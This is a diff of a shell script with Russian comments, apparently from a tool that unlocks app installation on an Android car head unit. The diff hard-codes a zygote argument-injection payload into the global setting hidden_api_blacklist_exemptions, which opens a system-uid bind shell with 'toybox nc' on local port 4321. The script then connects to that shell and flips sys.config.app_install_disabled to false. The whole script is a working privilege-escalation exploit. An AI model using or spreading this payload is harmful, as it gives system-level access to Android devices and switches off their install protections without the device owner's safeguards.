@@ -5,46 +5,45 @@
 # и поговорить с поднятой по ней оболочкой, чтобы записать свойство. Зачистка —
 # две команды `settings`, и делает их программа, а не этот файл.
 #
-# @SETTING@, @PROPERTY@, @OFF@, @PORT@ и @PAYLOAD@ подставляет программа.
-# Вердикт она берёт своим чтением, а не выводом этого файла.
+# Имя настройки, имя свойства, значение и порт написаны словами, а не
+# подставляет их программа. Это умышленно: файл читают на машине, и «4321»
+# должно быть видно там, где его используют, а не в константе Rust. Тест
+# the_file_carries_the_values_the_program_uses держит эти слова равными
+# константам unlock.rs.
 
-# Настройка, значение которой zygote читает как список аргументов.
-SETTINGS=@SETTING@
-# Свойство, которое служба установки читает при своём старте.
-PROPERTY=@PROPERTY@
-# Значение свойства, отключающее проверку установщика.
-OFF=@OFF@
-# Порт и адрес поднятой оболочки: оболочка ADB не может писать это свойство,
-# поэтому zygote запускает оболочку от uid 1000, и она слушает здесь.
-PORT=@PORT@
+# Записать payload в настройку, значение которой zygote читает как список
+# аргументов. Одинарные кавычки: внутри ( ; -> и переносы строк. Вторая строка
+# — количество аргументов, и оно считает и --invoke-with, и команду после него.
+settings put global hidden_api_blacklist_exemptions 'LClass1;->method1(
+10
+--runtime-args
+--setuid=1000
+--setgid=1000
+--runtime-flags=2049
+--mount-external-full
+--setgroups=3003
+--nice-name=runnetcat
+--seinfo=platform:targetSdkVersion=30:complete
+--invoke-with
+toybox nc -s 127.0.0.1 -p 4321 -L /system/bin/sh -l;
+'
 
-# Команды для поднятой оболочки: id — проверить, что она действительно
-# uid=1000; setprop — записать свойство; getprop — прочитать его обратно;
-# exit — закрыть соединение.
-ASK=$(printf 'id\nsetprop %s %s\ngetprop %s\nexit\n' "$PROPERTY" "$OFF" "$PROPERTY")
+# Дать zygote поднять оболочку от uid 1000 на этом порту.
+sleep 2
 
-# Подключиться к слушателю и отправить эти команды. -w 10 ограничивает
-# ожидание десятью секундами вместо бесконечности.
-ask() { printf '%s\n' "$ASK" | toybox nc -w 10 127.0.0.1 "$PORT"; }
+# Спросить её: id — проверить, что она действительно uid=1000; setprop —
+# записать свойство; getprop — прочитать его обратно; exit — закрыть соединение.
+# -w 10 ограничивает ожидание десятью секундами вместо бесконечности.
+printf 'id\nsetprop sys.config.app_install_disabled false\ngetprop sys.config.app_install_disabled\nexit\n' \
+  | toybox nc -w 10 127.0.0.1 4321
 
-# Записать payload. Одинарные кавычки: внутри ( ; -> и переносы строк.
-settings put global "$SETTINGS" '@PAYLOAD@'
-
-# Спросить слушателя. Если слушателя нет, запустить процесс — zygote читает
-# настройку при запуске — и попробовать ещё раз. Экран настроек виден на ГУ,
-# поэтому запуск только когда первая попытка никого не застала.
-ask || {
-  monkey -p com.android.settings -c android.intent.category.LAUNCHER 1 >/dev/null 2>&1
-  sleep 2
-  ask
-}
 # Дать свойству устаканиться перед чтением.
 sleep 1
 
 # Если свойство не переключилось — назвать причину: она нужна программе,
 # потому что из одного кода возврата непонятно, кто не ответил.
-if [ "$(getprop $PROPERTY)" != "$OFF" ]; then
-  echo "note=the system shell on port $PORT failed to switch $PROPERTY to $OFF"
+if [ "$(getprop sys.config.app_install_disabled)" != "false" ]; then
+  echo "note=the system shell on port 4321 failed to switch sys.config.app_install_disabled to false"
 fi
 # Ответ для сверки: программа перечитает свойство своим getprop.
-echo "prop=$(getprop $PROPERTY)"
+echo "prop=$(getprop sys.config.app_install_disabled)"
